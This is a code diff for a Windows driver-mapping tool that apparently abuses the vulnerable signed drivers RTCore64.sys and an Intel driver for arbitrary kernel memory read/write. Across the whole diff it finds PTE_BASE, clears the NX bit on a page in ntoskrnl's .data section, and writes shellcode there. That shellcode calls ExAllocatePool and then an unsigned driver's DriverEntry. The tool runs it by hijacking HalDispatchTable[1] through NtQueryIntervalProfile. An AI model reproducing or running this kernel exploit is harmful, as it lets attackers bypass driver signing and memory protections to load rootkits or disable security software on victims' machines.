@@ -405,6 +405,131 @@ static ULONG64 GetKernelExport(ULONG64 kernelBase, const char *funcName)
 /*  PE MANUAL MAP                                                     */
 /* ================================================================== */
 
+/*
+ * Find PTE_BASE by reading MiGetPteAddress from ntoskrnl.
+ * MiGetPteAddress begins with: mov rax, <PTE_BASE>
+ * which is: 48 C7 C0 xx xx xx xx (or 48 B8 for movabs)
+ */
+static ULONG64 FindPteBase(ULONG64 kernelBase)
+{
+    HMODULE localNtos = LoadLibraryExA("ntoskrnl.exe", NULL, DONT_RESOLVE_DLL_REFERENCES);
+    if (!localNtos) return 0;
+
+    ULONG64 localAddr = (ULONG64)GetProcAddress(localNtos, "MmGetVirtualForPhysical");
+    if (!localAddr) { FreeLibrary(localNtos); return 0; }
+
+    ULONG64 offset = localAddr - (ULONG64)localNtos;
+    ULONG64 kernelFunc = kernelBase + offset;
+    FreeLibrary(localNtos);
+
+    BYTE code[64];
+    if (!RTCore_ReadMem(kernelFunc, code, 64)) return 0;
+
+    for (int i = 0; i < 50; i++) {
+        if (code[i] == 0x48 && code[i+1] == 0xB8) {
+            ULONG64 val = *(ULONG64 *)(code + i + 2);
+            if ((val & 0xFFFF000000000000ULL) == 0xFFFF000000000000ULL) {
+                printf("[+] PTE_BASE: 0x%llX\n", (unsigned long long)val);
+                return val;
+            }
+        }
+    }
+    return 0;
+}
+
+static ULONG64 GetPteAddress(ULONG64 pteBase, ULONG64 va)
+{
+    return pteBase + ((va >> 12) << 3);
+}
+
+/*
+ * Find ntoskrnl .data section virtual address (writable kernel memory).
+ */
+static ULONG64 FindNtoskrnlDataSection(ULONG64 kernelBase, ULONG *outSize)
+{
+    BYTE peHeader[0x1000];
+    IMAGE_DOS_HEADER *dos;
+    IMAGE_NT_HEADERS64 *nt;
+    IMAGE_SECTION_HEADER *sec;
+
+    if (!RTCore_ReadMem(kernelBase, peHeader, 0x1000))
+        return 0;
+
+    dos = (IMAGE_DOS_HEADER *)peHeader;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return 0;
+
+    nt = (IMAGE_NT_HEADERS64 *)(peHeader + dos->e_lfanew);
+    sec = IMAGE_FIRST_SECTION(nt);
+
+    for (USHORT i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        if (memcmp(sec[i].Name, ".data", 5) == 0) {
+            *outSize = sec[i].Misc.VirtualSize;
+            return kernelBase + sec[i].VirtualAddress;
+        }
+    }
+    return 0;
+}
+
+/*
+ * Execute shellcode in kernel via HalDispatchTable hijack.
+ * scratchAddr must be a kernel virtual address (executable+writable).
+ * resultAddr is where the shellcode stores its return value.
+ * Returns TRUE if execution succeeded.
+ */
+static BOOL ExecuteKernelShellcode(ULONG64 kernelBase, ULONG64 scratchAddr,
+                                    BYTE *shellcode, ULONG scSize,
+                                    ULONG64 resultAddr)
+{
+    ULONG64 fnHalDispatch = GetKernelExport(kernelBase, "HalDispatchTable");
+    if (!fnHalDispatch) {
+        printf("[!] Cannot resolve HalDispatchTable\n");
+        return FALSE;
+    }
+
+    ULONG64 halEntry1Addr = fnHalDispatch + 8;
+
+    /* save original HalDispatchTable[1] */
+    ULONG64 originalHalFunc = 0;
+    BYTE halBuf[8] = {0};
+    Intel_Memcpy((ULONG64)halBuf, halEntry1Addr, 8);
+    originalHalFunc = *(ULONG64 *)halBuf;
+
+    printf("[*] Original HalDispatch[1]: 0x%p\n", (void *)(ULONG_PTR)originalHalFunc);
+
+    /* save original bytes at scratch location */
+    BYTE savedBytes[128];
+    Intel_Memcpy((ULONG64)savedBytes, scratchAddr, scSize > 128 ? 128 : scSize);
+
+    /* zero result area */
+    BYTE zeros[8] = {0};
+    Intel_Memcpy(resultAddr, (ULONG64)zeros, 8);
+
+    /* write shellcode to kernel scratch address */
+    Intel_Memcpy(scratchAddr, (ULONG64)shellcode, scSize);
+
+    /* point HalDispatchTable[1] to our shellcode */
+    Intel_Memcpy(halEntry1Addr, (ULONG64)&scratchAddr, 8);
+
+    /* trigger execution */
+    typedef NTSTATUS(NTAPI *pNtQueryIntervalProfile)(ULONG, PULONG);
+    pNtQueryIntervalProfile NtQIP = (pNtQueryIntervalProfile)GetProcAddress(
+        GetModuleHandleA("ntdll.dll"), "NtQueryIntervalProfile");
+
+    if (NtQIP) {
+        ULONG interval = 0;
+        NtQIP(2, &interval);
+    }
+
+    /* restore HalDispatchTable[1] */
+    Intel_Memcpy(halEntry1Addr, (ULONG64)&originalHalFunc, 8);
+
+    /* restore original bytes at scratch */
+    Intel_Memcpy(scratchAddr, (ULONG64)savedBytes, scSize > 128 ? 128 : scSize);
+
+    printf("[+] HalDispatchTable restored\n");
+    return TRUE;
+}
+
 static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
 {
     HANDLE hFile;
@@ -453,89 +578,82 @@ static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
 
     printf("[*] Driver image size: 0x%X\n", nt->OptionalHeader.SizeOfImage);
 
-    /* allocate kernel memory via ExAllocatePool */
+    /* ============================================================ */
+    /* TEST RTCore virtual R/W                                      */
+    /* ============================================================ */
+
+    {
+        BYTE mzTest[2] = {0};
+        if (!RTCore_ReadMem(kernelBase, mzTest, 2) || mzTest[0] != 'M' || mzTest[1] != 'Z') {
+            printf("[!] RTCore virtual memory R/W failed (cannot read kernel MZ header)\n");
+            printf("[!] RTCore64.sys version may be incompatible\n");
+            goto cleanup;
+        }
+        printf("[+] RTCore virtual R/W verified (kernel MZ header OK)\n");
+    }
+
+    /* ============================================================ */
+    /* FIND SCRATCH SPACE IN KERNEL .data SECTION                   */
+    /* ============================================================ */
+
+    ULONG dataSecSize = 0;
+    ULONG64 dataSecAddr = FindNtoskrnlDataSection(kernelBase, &dataSecSize);
+    if (!dataSecAddr || dataSecSize < 0x200) {
+        printf("[!] Cannot find ntoskrnl .data section\n");
+        goto cleanup;
+    }
+
+    /* use end of .data section as scratch (less likely to be in active use) */
+    ULONG64 scratchAddr = dataSecAddr + dataSecSize - 0x200;
+    ULONG64 resultAddr  = scratchAddr + 0x100;
+
+    printf("[+] Scratch space: 0x%p (.data + 0x%X)\n",
+           (void *)(ULONG_PTR)scratchAddr, dataSecSize - 0x200);
+
+    /* ============================================================ */
+    /* FIND PTE_BASE AND MAKE SCRATCH PAGE EXECUTABLE               */
+    /* ============================================================ */
+
+    ULONG64 pteBase = FindPteBase(kernelBase);
+    ULONG64 originalPte = 0;
+    ULONG64 scratchPte = 0;
+    BOOL pteModified = FALSE;
+
+    if (pteBase) {
+        scratchPte = GetPteAddress(pteBase, scratchAddr);
+        BYTE pteBuf[8];
+        Intel_Memcpy((ULONG64)pteBuf, scratchPte, 8);
+        originalPte = *(ULONG64 *)pteBuf;
+
+        /* clear NX bit (bit 63) to make page executable */
+        ULONG64 newPte = originalPte & ~(1ULL << 63);
+        Intel_Memcpy(scratchPte, (ULONG64)&newPte, 8);
+        pteModified = TRUE;
+        printf("[+] PTE modified: NX bit cleared for scratch page\n");
+    } else {
+        printf("[!] Cannot find PTE_BASE, trying without PTE modification...\n");
+    }
+
+    /* ============================================================ */
+    /* RESOLVE KERNEL EXPORTS                                       */
+    /* ============================================================ */
+
     ULONG64 fnExAllocatePool = GetKernelExport(kernelBase, "ExAllocatePool");
     if (!fnExAllocatePool) {
         printf("[!] Cannot resolve ExAllocatePool\n");
+        if (pteModified) Intel_Memcpy(scratchPte, (ULONG64)&originalPte, 8);
         goto cleanup;
     }
 
-    /*
-     * We can't directly call kernel functions, so we use a shellcode approach:
-     * 1. Allocate pool via Intel driver's physical memory operations
-     * 2. Copy our driver image there
-     * 3. Set up a call gate to invoke DriverEntry
-     *
-     * Alternative: use the IOCTL_MEMCPY to call ExAllocatePool indirectly
-     * by writing a small shellcode stub that the Intel driver executes
-     */
+    /* ============================================================ */
+    /* BUILD AND EXECUTE ExAllocatePool SHELLCODE                   */
+    /* ============================================================ */
 
-    /* allocate local mapped image */
-    mappedImage = (BYTE *)VirtualAlloc(NULL, nt->OptionalHeader.SizeOfImage,
-                                       MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
-    if (!mappedImage) {
-        printf("[!] VirtualAlloc failed\n");
-        goto cleanup;
-    }
-
-    /* copy headers */
-    memcpy(mappedImage, fileBuffer, nt->OptionalHeader.SizeOfHeaders);
-
-    /* copy sections */
-    sec = IMAGE_FIRST_SECTION(nt);
-    for (i = 0; i < nt->FileHeader.NumberOfSections; i++) {
-        if (sec[i].SizeOfRawData > 0) {
-            memcpy(mappedImage + sec[i].VirtualAddress,
-                   fileBuffer + sec[i].PointerToRawData,
-                   sec[i].SizeOfRawData);
-        }
-    }
-
-    /* find a kernel memory region via physical memory mapping */
-    /* we use Intel driver to allocate contiguous physical memory */
     ULONG imageSize = nt->OptionalHeader.SizeOfImage;
-    ULONG64 allocPhys = 0;
-    ULONG64 allocVirt = 0;
-    ULONG64 allocSection = 0;
 
-    /* scan for free physical memory pages above 1MB */
-    /* practical approach: use MmAllocateContiguousMemory via kernel shellcode */
+    printf("[*] Allocating kernel memory (%u bytes)...\n", imageSize);
 
-    /*
-     * Shellcode approach:
-     * 1. Write a small shellcode that calls ExAllocatePool(NonPagedPool, size)
-     * 2. Place it in a mapped physical page
-     * 3. Redirect execution to it via Intel driver
-     * 4. Read back the allocated address
-     *
-     * Simplified: use the Intel driver's contiguous alloc IOCTL
-     */
-
-    printf("[*] Allocating kernel memory via Intel driver...\n");
-
-    /* use physical memory map to find and use kernel pool */
-    /* map a page of physical memory we can use as scratch */
-    ULONG64 scratchPhys = 0x100000; /* 1MB mark — usually free */
-    ULONG64 scratchVirt = 0;
-    ULONG64 scratchSection = 0;
-
-    if (!Intel_MapPhysical(scratchPhys, 0x1000, &scratchVirt, &scratchSection)) {
-        printf("[!] Cannot map scratch physical memory\n");
-        goto cleanup;
-    }
-
-    /*
-     * Build shellcode to call ExAllocatePool and store result
-     *
-     * mov rcx, 0                    ; NonPagedPool
-     * mov rdx, imageSize            ; size
-     * mov rax, ExAllocatePool       ; function address
-     * call rax
-     * mov [scratchAddr], rax        ; store result
-     * ret
-     */
-
-    BYTE shellcode[64] = {0};
+    BYTE shellcode[80] = {0};
     ULONG scOffset = 0;
 
     /* mov ecx, 0 (NonPagedPool) */
@@ -558,7 +676,7 @@ static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
     *(ULONG64 *)(shellcode + scOffset) = fnExAllocatePool;
     scOffset += 8;
 
-    /* sub rsp, 0x28 (shadow space) */
+    /* sub rsp, 0x28 */
     shellcode[scOffset++] = 0x48;
     shellcode[scOffset++] = 0x83;
     shellcode[scOffset++] = 0xEC;
@@ -574,12 +692,10 @@ static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
     shellcode[scOffset++] = 0xC4;
     shellcode[scOffset++] = 0x28;
 
-    /* store result at scratch + 0x100 */
-    /* mov [rip+offset], rax — we'll use absolute addressing */
-    /* mov r11, scratchVirt+0x100 */
+    /* mov r11, resultAddr */
     shellcode[scOffset++] = 0x49;
     shellcode[scOffset++] = 0xBB;
-    *(ULONG64 *)(shellcode + scOffset) = scratchVirt + 0x100;
+    *(ULONG64 *)(shellcode + scOffset) = resultAddr;
     scOffset += 8;
 
     /* mov [r11], rax */
@@ -590,77 +706,47 @@ static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
     /* ret */
     shellcode[scOffset++] = 0xC3;
 
-    /* write shellcode to scratch page */
-    Intel_Memcpy(scratchVirt, (ULONG64)shellcode, scOffset);
-
-    /* zero the result area */
-    BYTE zeros[8] = {0};
-    Intel_Memcpy(scratchVirt + 0x100, (ULONG64)zeros, 8);
-
-    /*
-     * Execute shellcode by hijacking a kernel thread's RIP
-     * This is the tricky part — we need to redirect execution.
-     *
-     * Common approach: overwrite a function pointer that gets called,
-     * like HalDispatchTable+0x8 (HaliQuerySystemInformation),
-     * trigger NtQueryIntervalProfile, our shellcode runs, restore original.
-     */
-
     printf("[*] Hijacking HalDispatchTable for shellcode execution...\n");
 
-    /* find HalDispatchTable */
-    ULONG64 fnHalDispatch = GetKernelExport(kernelBase, "HalDispatchTable");
-    if (!fnHalDispatch) {
-        printf("[!] Cannot resolve HalDispatchTable\n");
-        Intel_UnmapPhysical(scratchVirt, scratchSection);
+    if (!ExecuteKernelShellcode(kernelBase, scratchAddr, shellcode, scOffset, resultAddr)) {
+        if (pteModified) Intel_Memcpy(scratchPte, (ULONG64)&originalPte, 8);
         goto cleanup;
     }
 
-    /* read original HalDispatchTable[1] */
-    ULONG64 originalHalFunc = 0;
-    ULONG64 halEntry1Addr = fnHalDispatch + 8;
-    ULONG64 halPhysAddr = 0;
-
-    /* read via memcpy to local buffer */
-    BYTE halBuf[8] = {0};
-    Intel_Memcpy((ULONG64)halBuf, halEntry1Addr, 8);
-    originalHalFunc = *(ULONG64 *)halBuf;
-
-    printf("[*] Original HalDispatch[1]: 0x%llX\n", (unsigned long long)originalHalFunc);
-
-    /* overwrite with our shellcode address (scratchVirt) */
-    /* first get physical addr of scratch page for the shellcode */
-    ULONG64 shellcodeKernelAddr = scratchVirt;
-
-    /* write shellcode addr to HalDispatchTable[1] */
-    Intel_Memcpy(halEntry1Addr, (ULONG64)&shellcodeKernelAddr, 8);
-
-    /* trigger NtQueryIntervalProfile to call our shellcode */
-    typedef NTSTATUS(NTAPI *pNtQueryIntervalProfile)(ULONG, PULONG);
-    pNtQueryIntervalProfile NtQIP = (pNtQueryIntervalProfile)GetProcAddress(
-        GetModuleHandleA("ntdll.dll"), "NtQueryIntervalProfile");
-
-    if (NtQIP) {
-        ULONG interval = 0;
-        NtQIP(2, &interval);  /* ProfileTotalIssues = 2 */
-    }
-
-    /* restore original HalDispatchTable[1] */
-    Intel_Memcpy(halEntry1Addr, (ULONG64)&originalHalFunc, 8);
-    printf("[+] HalDispatchTable restored\n");
-
-    /* read allocated address from scratch + 0x100 */
+    /* read ExAllocatePool result */
     ULONG64 kernelAlloc = 0;
-    Intel_Memcpy((ULONG64)&kernelAlloc, scratchVirt + 0x100, 8);
-
-    Intel_UnmapPhysical(scratchVirt, scratchSection);
+    Intel_Memcpy((ULONG64)&kernelAlloc, resultAddr, 8);
 
     if (kernelAlloc == 0) {
         printf("[!] Kernel allocation failed (ExAllocatePool returned NULL)\n");
+        if (pteModified) Intel_Memcpy(scratchPte, (ULONG64)&originalPte, 8);
         goto cleanup;
     }
 
-    printf("[+] Kernel memory allocated at: 0x%llX\n", (unsigned long long)kernelAlloc);
+    printf("[+] Kernel memory allocated at: 0x%p\n", (void *)(ULONG_PTR)kernelAlloc);
+
+    /* ============================================================ */
+    /* PREPARE LOCAL IMAGE                                          */
+    /* ============================================================ */
+
+    mappedImage = (BYTE *)VirtualAlloc(NULL, nt->OptionalHeader.SizeOfImage,
+                                       MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!mappedImage) {
+        printf("[!] VirtualAlloc failed\n");
+        if (pteModified) Intel_Memcpy(scratchPte, (ULONG64)&originalPte, 8);
+        goto cleanup;
+    }
+
+    memcpy(mappedImage, fileBuffer, nt->OptionalHeader.SizeOfHeaders);
+
+    sec = IMAGE_FIRST_SECTION(nt);
+    for (i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        if (sec[i].SizeOfRawData > 0) {
+            memcpy(mappedImage + sec[i].VirtualAddress,
+                   fileBuffer + sec[i].PointerToRawData,
+                   sec[i].SizeOfRawData);
+        }
+    }
 
     /* ============================================================ */
     /* PROCESS RELOCATIONS                                          */
@@ -707,18 +793,15 @@ static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
         while (imp->Name) {
             char *moduleName = (char *)(mappedImage + imp->Name);
 
-            /* load the usermode copy to resolve RVAs */
             HMODULE localMod = LoadLibraryExA(moduleName, NULL, DONT_RESOLVE_DLL_REFERENCES);
             ULONG64 kernelModBase = 0;
 
-            /* find kernel base of this module */
             if (_stricmp(moduleName, "ntoskrnl.exe") == 0 ||
                 _stricmp(moduleName, "NTOSKRNL.EXE") == 0 ||
                 _stricmp(moduleName, "ntkrnlmp.exe") == 0) {
                 kernelModBase = kernelBase;
             } else {
-                /* resolve other kernel modules */
-                kernelModBase = kernelBase; /* fallback — most imports are from ntoskrnl */
+                kernelModBase = kernelBase;
             }
 
             IMAGE_THUNK_DATA64 *origThunk = (IMAGE_THUNK_DATA64 *)
@@ -730,7 +813,6 @@ static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
                 ULONG64 funcAddr = 0;
 
                 if (origThunk->u1.Ordinal & IMAGE_ORDINAL_FLAG64) {
-                    /* ordinal import */
                     WORD ordinal = (WORD)(origThunk->u1.Ordinal & 0xFFFF);
                     if (localMod) {
                         ULONG64 localFunc = (ULONG64)GetProcAddress(localMod, MAKEINTRESOURCEA(ordinal));
@@ -738,7 +820,6 @@ static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
                             funcAddr = kernelModBase + (localFunc - (ULONG64)localMod);
                     }
                 } else {
-                    /* name import */
                     IMAGE_IMPORT_BY_NAME *ibn = (IMAGE_IMPORT_BY_NAME *)
                         (mappedImage + origThunk->u1.AddressOfData);
 
@@ -748,10 +829,8 @@ static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
                             funcAddr = kernelModBase + (localFunc - (ULONG64)localMod);
                     }
 
-                    if (funcAddr == 0) {
-                        /* try resolving directly */
+                    if (funcAddr == 0)
                         funcAddr = GetKernelExport(kernelBase, ibn->Name);
-                    }
                 }
 
                 firstThunk->u1.Function = funcAddr;
@@ -779,16 +858,7 @@ static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
     /* ============================================================ */
 
     ULONG64 entryPoint = kernelAlloc + nt->OptionalHeader.AddressOfEntryPoint;
-    printf("[*] Calling DriverEntry at 0x%llX...\n", (unsigned long long)entryPoint);
-
-    /*
-     * Build shellcode to call DriverEntry(DriverObject=NULL, RegistryPath=NULL)
-     * and store NTSTATUS result
-     */
-    if (!Intel_MapPhysical(scratchPhys, 0x1000, &scratchVirt, &scratchSection)) {
-        printf("[!] Cannot remap scratch page\n");
-        goto cleanup;
-    }
+    printf("[*] Calling DriverEntry at 0x%p...\n", (void *)(ULONG_PTR)entryPoint);
 
     scOffset = 0;
     memset(shellcode, 0, sizeof(shellcode));
@@ -825,12 +895,13 @@ static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
     shellcode[scOffset++] = 0xC4;
     shellcode[scOffset++] = 0x28;
 
-    /* store result */
+    /* mov r11, resultAddr */
     shellcode[scOffset++] = 0x49;
     shellcode[scOffset++] = 0xBB;
-    *(ULONG64 *)(shellcode + scOffset) = scratchVirt + 0x100;
+    *(ULONG64 *)(shellcode + scOffset) = resultAddr;
     scOffset += 8;
 
+    /* mov [r11], rax */
     shellcode[scOffset++] = 0x49;
     shellcode[scOffset++] = 0x89;
     shellcode[scOffset++] = 0x03;
@@ -838,25 +909,19 @@ static BOOL MapDriverToKernel(const char *driverPath, ULONG64 kernelBase)
     /* ret */
     shellcode[scOffset++] = 0xC3;
 
-    Intel_Memcpy(scratchVirt, (ULONG64)shellcode, scOffset);
-    Intel_Memcpy(scratchVirt + 0x100, (ULONG64)zeros, 8);
-
-    /* hijack HalDispatchTable again */
-    Intel_Memcpy(halEntry1Addr, (ULONG64)&shellcodeKernelAddr, 8);
-
-    if (NtQIP) {
-        ULONG interval = 0;
-        NtQIP(2, &interval);
+    if (!ExecuteKernelShellcode(kernelBase, scratchAddr, shellcode, scOffset, resultAddr)) {
+        if (pteModified) Intel_Memcpy(scratchPte, (ULONG64)&originalPte, 8);
+        goto cleanup;
     }
 
-    /* restore */
-    Intel_Memcpy(halEntry1Addr, (ULONG64)&originalHalFunc, 8);
-
-    /* read result */
     ULONG64 ntStatus = 0;
-    Intel_Memcpy((ULONG64)&ntStatus, scratchVirt + 0x100, 8);
+    Intel_Memcpy((ULONG64)&ntStatus, resultAddr, 8);
 
-    Intel_UnmapPhysical(scratchVirt, scratchSection);
+    /* restore PTE */
+    if (pteModified) {
+        Intel_Memcpy(scratchPte, (ULONG64)&originalPte, 8);
+        printf("[+] PTE restored\n");
+    }
 
     printf("[+] DriverEntry returned: 0x%08X\n", (unsigned)(ntStatus & 0xFFFFFFFF));
 
